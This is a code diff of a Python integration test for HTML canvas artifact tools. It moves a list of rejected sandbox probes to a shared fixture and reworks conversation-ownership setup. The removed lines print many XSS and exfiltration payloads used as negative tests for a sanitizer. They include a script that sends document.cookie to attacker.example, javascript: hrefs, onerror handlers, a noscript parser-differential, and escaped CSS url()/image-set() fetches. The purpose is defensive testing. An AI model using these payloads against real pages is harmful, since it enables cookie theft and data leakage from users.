@@ -1,16 +1,15 @@
 """Integration contract for ``create_html_canvas`` and ``create_motion_html_canvas`` executed through ``Tool.run``.
 
-Every case runs against a freshly provisioned, migrated and bootstrapped tenant database. The rejected payloads are
-the 25 sandbox probes from the tool-review smoke run plus the bypasses confirmed in real Chromium (CSP displacement by
-a ``<head>`` comment or a ``<header>`` without ``<head>``, escaped CSS ``url()``, ``image-set()``, SVG ``<set>``
-href animation, and the ``<noscript>`` parser differential that executed script in the motion player). Each must
-surface a typed, non-retryable ``VALIDATION_ERROR`` and leave no artifact row. Legitimate rich canvases must still be
-stored, and what is stored is the validator's canonical serialization, never the supplied string.
+The full static/motion security corpus belongs to the pure validator tests. These database cases retain a
+representative parser differential through each actual tool, requiring a typed, non-retryable ``VALIDATION_ERROR``
+and no artifact row. Positive cases prove rich canvases reach storage as the validator's canonical serialization,
+including the renderer's real-head CSP anchor and the direct agent-persistence boundary.
 """
 
 from __future__ import annotations
 
 from collections.abc import AsyncIterator
+from contextlib import asynccontextmanager
 import os
 import re
 from typing import Any
@@ -22,181 +21,28 @@ import pytest_asyncio
 from framework.artifacts.html_safety import validate_html_canvas_document
 from framework.artifacts.specs import ArtifactContentValidationError
 from framework.bootstrap.tenant_bootstrap import bootstrap_tenant
+from framework.context.tool_context import clear_context
 from framework.database.base import ConversationPartData
 from framework.database.connection import _tenant_database_registry, get_database, tenant_context
 from framework.database.tenant_provisioning import TenantProvisioner
 from framework.models.executable import Event, EventType
+from framework.services.agent_chat_runtime import settle_conversation_run
 from framework.services.artifact_service import ArtifactService
 from framework.services.conversation_service import ConversationService
+from framework.services.response_write_fences import bind_response_root, standalone_conversation_writer
 from framework.tools.runtime_context import build_tool_runtime_context
+from framework.utils.async_tasks import drain_background_tasks
 from framework.utils.datetime_utils import utc_now_naive
+from tests.fixtures.html_canvas_security import _REJECTED, _motion, _probe
+from tests.fixtures.principals import canonical_test_user_id, set_full_context_fixture
 from tests.utils.real_data_factory import RealTestDataFactory
 from tools.internal.html_canvas import create_html_canvas, create_motion_html_canvas
 
 pytestmark = [pytest.mark.integration, pytest.mark.database, pytest.mark.asyncio(loop_scope="module")]
 
 _TENANT_PREFIX = "processing-test-html-canvas-"
+_OWNER = canonical_test_user_id("html-canvas-owner")
 _TOOLS = {"create_html_canvas": create_html_canvas, "create_motion_html_canvas": create_motion_html_canvas}
-_HEAD = '<!doctype html><html><head><meta charset="utf-8"><style>body{font-family:sans-serif}</style></head>'
-_MOTION_FRAME = '<main data-motion-canvas><section class="motion-frame" data-duration="3">Frame</section></main>'
-_EXTERNAL = "https://attacker.example"
-
-
-def _probe(body: str, *, head: str = _HEAD) -> str:
-    return f"{head}<body><h1>Probe</h1>{body}</body></html>"
-
-
-def _head_probe(head_extra: str) -> str:
-    return _probe("", head=_HEAD.replace("<style>", f"{head_extra}<style>", 1))
-
-
-_REJECTED: dict[str, tuple[str, str]] = {
-    "canonical_html_too_large": (
-        _probe("<pre>" + "&" * 110_000 + "</pre>"),
-        "HTML exceeds the 512KB limit.",
-    ),
-    "deeply_nested_html": (
-        _probe("<div>" * 2_000 + "Nested" + "</div>" * 2_000),
-        "HTML nesting exceeds the 128-element limit.",
-    ),
-    # The 25 sandbox probes from the tool-review smoke run.
-    "script_tag": (
-        _probe(f"<script>fetch('{_EXTERNAL}/x?c='+document.cookie)</script>"),
-        "Unsupported HTML tag <script>.",
-    ),
-    "svg_script": (_probe("<svg><script>alert(1)</script></svg>"), "Unsupported HTML tag <script>."),
-    "inline_onerror": (
-        _probe('<img src="data:image/png;base64,AAAA" onerror="alert(1)">'),
-        "Inline event handlers are not supported.",
-    ),
-    "javascript_href": (
-        _probe('<a href="javascript:alert(1)">x</a>'),
-        "External or active URL is not supported in href.",
-    ),
-    "svg_animate_href_js": (
-        _probe(
-            '<svg><a><animate attributeName="href" values="javascript:alert(1)"/><text x="10" y="20">c</text></a></svg>'
-        ),
-        "External or active URL is not supported in href.",
-    ),
-    "svg_set_href_external": (
-        _probe(f'<svg><image width="10" height="10"><set attributeName="href" to="{_EXTERNAL}/p.png"/></image></svg>'),
-        "External or active URL is not supported in href.",
-    ),
-    "external_img": (_probe(f'<img src="{_EXTERNAL}/pixel.png">'), "External or active URL is not supported in src."),
-    "external_stylesheet": (
-        _head_probe(f'<link rel="stylesheet" href="{_EXTERNAL}/x.css">'),
-        "Only Google Fonts stylesheet/preconnect links are supported.",
-    ),
-    "css_url_external": (
-        _probe(f'<div style="background:url({_EXTERNAL}/p.png)">x</div>'),
-        "Remote, relative, or active CSS url() values are not supported.",
-    ),
-    "css_import": (_head_probe(f"<style>@import '{_EXTERNAL}/x.css';</style>"), "CSS @import is not supported."),
-    "css_image_set_external": (
-        _head_probe(f'<style>body{{background-image:image-set("{_EXTERNAL}/p.png" 1x)}}</style>'),
-        "CSS image-set() is not supported.",
-    ),
-    "css_escaped_url": (
-        _head_probe(f"<style>body{{background:u\\72l({_EXTERNAL}/p.png)}}</style>"),
-        "Remote, relative, or active CSS url() values are not supported.",
-    ),
-    "css_font_face_src_external": (
-        _head_probe(f"<style>@font-face{{font-family:x;src:url({_EXTERNAL}/f.woff)}}</style>"),
-        "Remote, relative, or active CSS url() values are not supported.",
-    ),
-    "meta_refresh": (
-        _head_probe(f'<meta http-equiv="refresh" content="0;url={_EXTERNAL}">'),
-        "meta http-equiv is not supported in HTML canvas artifacts.",
-    ),
-    "base_tag": (_head_probe(f'<base href="{_EXTERNAL}/">'), "Unsupported HTML tag <base>."),
-    "iframe_srcdoc": (_probe('<iframe srcdoc="<script>alert(1)</script>"></iframe>'), "Unsupported HTML tag <iframe>."),
-    "object_embed": (_probe(f'<object data="{_EXTERNAL}/x.swf"></object>'), "Unsupported HTML tag <object>."),
-    "form_tag": (_probe(f'<form action="{_EXTERNAL}"><button>go</button></form>'), "Unsupported HTML tag <form>."),
-    "svg_use_external": (
-        _probe(f'<svg><use href="{_EXTERNAL}/s.svg#a"/></svg>'),
-        "External or active URL is not supported in href.",
-    ),
-    "video_source_external": (
-        _probe(f'<video><source src="{_EXTERNAL}/v.mp4" type="video/mp4"></video>'),
-        "External or active URL is not supported in src.",
-    ),
-    "noscript_parser_differential": (
-        _probe('<noscript><p title="</noscript><img src=x onerror=alert(1)>"></p></noscript>'),
-        "Unsupported HTML tag <noscript>.",
-    ),
-    "comment_head_csp_displacement": (
-        f'<!-- <head> --><!doctype html><html><head><style>body{{background-image:image-set("{_EXTERNAL}/p.png" 1x)}}'
-        "</style></head><body>hi</body></html>",
-        "CSS image-set() is not supported.",
-    ),
-    "link_icon_googlefonts_host": (
-        _head_probe('<link rel="icon" href="https://fonts.googleapis.com/favicon.ico">'),
-        "Only Google Fonts stylesheet/preconnect links are supported.",
-    ),
-    "data_html_in_img": (
-        _probe('<img src="data:text/html,<script>alert(1)</script>">'),
-        "External or active URL is not supported in src.",
-    ),
-    "svg_data_image_with_script": (
-        _probe(
-            '<img src="data:image/svg+xml;base64,'
-            'PHN2ZyB4bWxucz0naHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmcnIG9ubG9hZD0nYWxlcnQoMSknLz4=">'
-        ),
-        "Inline event handlers are not supported.",
-    ),
-    # Bypasses confirmed in headless Chromium against the SPA renderer.
-    "displaced_escaped_url": (
-        f"<!-- <head> --><!doctype html><html><head><style>body{{background:u\\72l({_EXTERNAL}/d.png)}}</style>"
-        "</head><body>hi</body></html>",
-        "Remote, relative, or active CSS url() values are not supported.",
-    ),
-    "displaced_svg_set_href": (
-        '<!-- <head> --><!doctype html><html><head></head><body><svg><image width="10" height="10">'
-        f'<set attributeName="href" to="{_EXTERNAL}/d.png"/></image></svg></body></html>',
-        "External or active URL is not supported in href.",
-    ),
-    "header_no_head_displacement": (
-        "<!doctype html><html><body><header>Hi</header>"
-        f'<style>body{{background-image:image-set("{_EXTERNAL}/h.png" 1x)}}</style></body></html>',
-        "CSS image-set() is not supported.",
-    ),
-    "motion_noscript_img_onerror": (
-        _probe("<noscript><p title=\"</noscript><img src=x onerror='parent.postMessage(1,`*`)'>\"></p></noscript>"),
-        "Unsupported HTML tag <noscript>.",
-    ),
-    # Variants of the same classes.
-    "webkit_image_set": (
-        _probe(f"<div style=\"background:-webkit-image-set('{_EXTERNAL}/w.png' 1x)\">x</div>"),
-        "CSS image-set() is not supported.",
-    ),
-    "escaped_image_set": (
-        _head_probe(f'<style>body{{background:\\69mage-set("{_EXTERNAL}/e.png" 1x)}}</style>'),
-        "CSS image-set() is not supported.",
-    ),
-    "escaped_import": (_head_probe(f"<style>@\\69mport '{_EXTERNAL}/x.css';</style>"), "CSS @import is not supported."),
-    "svg_set_xlink_href": (
-        _probe(f'<svg><image><set attributeName="xlink:href" to="{_EXTERNAL}/x.png"/></image></svg>'),
-        "External or active URL is not supported in xlink:href.",
-    ),
-    "svg_animate_values_list": (
-        _probe('<svg><a><animate attributeName="HREF" values="#a; javascript:alert(1)"/></a></svg>'),
-        "External or active URL is not supported in href.",
-    ),
-    "svg_presentation_fill_url": (
-        _probe(f'<svg><rect fill="url({_EXTERNAL}/p.svg#g)"/></svg>'),
-        "Remote, relative, or active CSS url() values are not supported.",
-    ),
-    "body_background_attr": (
-        f'{_HEAD}<body background="{_EXTERNAL}/bg.png"><h1>Probe</h1></body></html>',
-        "External or active URL is not supported in background.",
-    ),
-    "svg_style_mxss": (
-        _probe("<svg><style>&lt;/style&gt;&lt;img src=x onerror=alert(1)&gt;</style></svg>"),
-        "Style blocks may not contain '<'.",
-    ),
-}
-
 _TEXTURE = (
     "data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='8' height='8'%3E"
     "%3Ccircle cx='4' cy='4' r='1' fill='%23cbd5e1'/%3E%3C/svg%3E"
@@ -305,21 +151,14 @@ async def tenant() -> AsyncIterator[str]:
 
 @pytest_asyncio.fixture(loop_scope="module")
 async def conversation(tenant: str) -> AsyncIterator[tuple[str, str]]:
-    """A real conversation with the agent message part the tool attributes its artifact to."""
+    """A real owned conversation; its attribution part is written by the actual consuming root."""
     async with tenant_context(tenant):
-        conv = await ConversationService.create_conversation(title="html canvas integration")
-        message_id = RealTestDataFactory.create_unique_id("msg")
-        await (await get_database()).create_conversation_part(
-            ConversationPartData(
-                id=message_id,
-                conversation_id=conv.id,
-                part_type="agent_text",
-                seq=1,
-                call_id=RealTestDataFactory.create_unique_id("root"),
-                content="designing a canvas",
-                started_at=utc_now_naive(),
-            )
+        agent = await (await get_database()).get_agent_by_name("MainAgent")
+        assert agent is not None
+        conv = await ConversationService.create_conversation(
+            title="html canvas integration", owner_user_id=_OWNER, agent_id=agent.id
         )
+        message_id = RealTestDataFactory.create_unique_id("msg")
     try:
         yield conv.id, message_id
     finally:
@@ -327,15 +166,57 @@ async def conversation(tenant: str) -> AsyncIterator[tuple[str, str]]:
             await ConversationService.delete_conversation(conv.id)
 
 
-async def _run(tenant: str, conversation: tuple[str, str], tool_name: str, arguments: dict[str, Any]) -> list[Event]:
+@asynccontextmanager
+async def _canvas_writer(tenant: str, conversation: tuple[str, str]):
     conversation_id, message_id = conversation
     async with tenant_context(tenant):
+        saved = await ConversationService.get_conversation(conversation_id)
+        assert saved is not None and saved.agent_id is not None
+        set_full_context_fixture(None, tenant, _OWNER, agent_id=saved.agent_id)
+        root_call_id = RealTestDataFactory.create_unique_id("root")
+        try:
+            async with standalone_conversation_writer(
+                conversation_id=conversation_id,
+                call_id=root_call_id,
+                parent_call_id=None,
+                user_id=_OWNER,
+                message_id=None,
+                agent_id=saved.agent_id,
+            ) as run:
+                assert run is not None
+                with bind_response_root(root_call_id):
+                    await (await get_database()).create_conversation_part(
+                        ConversationPartData(
+                            id=message_id,
+                            conversation_id=conversation_id,
+                            part_type="agent_text",
+                            seq=await ConversationService.reserve_conversation_part_seq_block(conversation_id, 1),
+                            call_id=root_call_id,
+                            parent_call_id=root_call_id,
+                            root_call_id=root_call_id,
+                            content="designing a canvas",
+                            started_at=utc_now_naive(),
+                        )
+                    )
+                    yield root_call_id, saved.agent_id
+                    await drain_background_tasks()
+                    assert await settle_conversation_run(run_id=run.id, status="completed") is None
+        finally:
+            clear_context()
+
+
+async def _run(tenant: str, conversation: tuple[str, str], tool_name: str, arguments: dict[str, Any]) -> list[Event]:
+    conversation_id, message_id = conversation
+    async with _canvas_writer(tenant, conversation) as (root_call_id, agent_id):
         runtime = build_tool_runtime_context(
             call_id=RealTestDataFactory.create_unique_id("html-canvas-call"),
+            parent_call_id=root_call_id,
+            root_call_id=root_call_id,
             conversation_id=conversation_id,
             message_id=message_id,
             tenant_id=tenant,
-            agent_id="MainAgent",
+            agent_id=agent_id,
+            user_id=_OWNER,
         )
         return [event async for event in _TOOLS[tool_name].get().run(arguments, runtime=runtime)]
 
@@ -343,10 +224,6 @@ async def _run(tenant: str, conversation: tuple[str, str], tool_name: str, argum
 async def _artifacts(tenant: str, conversation_id: str) -> list[Any]:
     async with tenant_context(tenant):
         return await ArtifactService.get_artifacts_by_conversation(conversation_id)
-
-
-def _motion(html: str) -> str:
-    return html.replace("</body>", f"{_MOTION_FRAME}</body>", 1)
 
 
 def _assert_csp_anchor_is_real_head(stored_html: str) -> None:
@@ -358,7 +235,7 @@ def _assert_csp_anchor_is_real_head(stored_html: str) -> None:
 
 
 @pytest.mark.parametrize("tool_name", sorted(_TOOLS))
-@pytest.mark.parametrize("probe", sorted(_REJECTED))
+@pytest.mark.parametrize("probe", ["noscript_parser_differential"])
 async def test_unsafe_canvas_is_rejected_before_any_artifact_row_exists(
     tenant: str, conversation: tuple[str, str], tool_name: str, probe: str
 ) -> None:
@@ -453,7 +330,7 @@ async def test_agent_emitted_canvas_persistence_applies_the_same_contract(
 ) -> None:
     """Fails when artifact persistence outside the tools stores unsafe or non-canonical canvas HTML."""
     conversation_id, message_id = conversation
-    async with tenant_context(tenant):
+    async with _canvas_writer(tenant, conversation):
         with pytest.raises(ArtifactContentValidationError) as rejected:
             await ArtifactService.create_artifact(
                 conversation_id=conversation_id,
